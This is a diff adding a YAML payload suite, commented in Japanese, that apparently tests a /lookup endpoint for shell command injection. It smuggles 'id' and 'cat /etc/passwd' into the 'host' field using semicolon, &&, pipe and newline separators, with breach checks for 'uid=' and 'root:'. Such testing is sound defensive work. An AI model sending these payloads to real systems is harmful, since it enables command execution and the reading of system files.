@@ -1,0 +1,44 @@
+# R1: ペイロードスイート
+# 「getent 以外のコマンドが実行されたか」が突破。
+# id の出力 "uid=" や /etc/passwd の "root:" が現れたら注入成功。
+# 区切り文字を変えたバイパス系（; && | 改行）を必ず含める。
+payloads:
+  - id: semicolon
+    description: セミコロンで別コマンドをつなぐ
+    request:
+      method: POST
+      path: /lookup
+      json: {host: "127.0.0.1; id"}
+    breach_when: {body_contains: "uid="}
+
+  - id: and-and
+    description: "&& でつなぐ（; を禁止しても回避できる）"
+    request:
+      method: POST
+      path: /lookup
+      json: {host: "127.0.0.1 && id"}
+    breach_when: {body_contains: "uid="}
+
+  - id: pipe
+    description: パイプでつなぐ
+    request:
+      method: POST
+      path: /lookup
+      json: {host: "127.0.0.1 | id"}
+    breach_when: {body_contains: "uid="}
+
+  - id: newline
+    description: 改行で次の行としてコマンドを追加する
+    request:
+      method: POST
+      path: /lookup
+      json: {host: "127.0.0.1\nid"}
+    breach_when: {body_contains: "uid="}
+
+  - id: read-passwd
+    description: 任意ファイルを読む（情報漏洩）
+    request:
+      method: POST
+      path: /lookup
+      json: {host: "127.0.0.1; cat /etc/passwd"}
+    breach_when: {body_contains: "root:"}
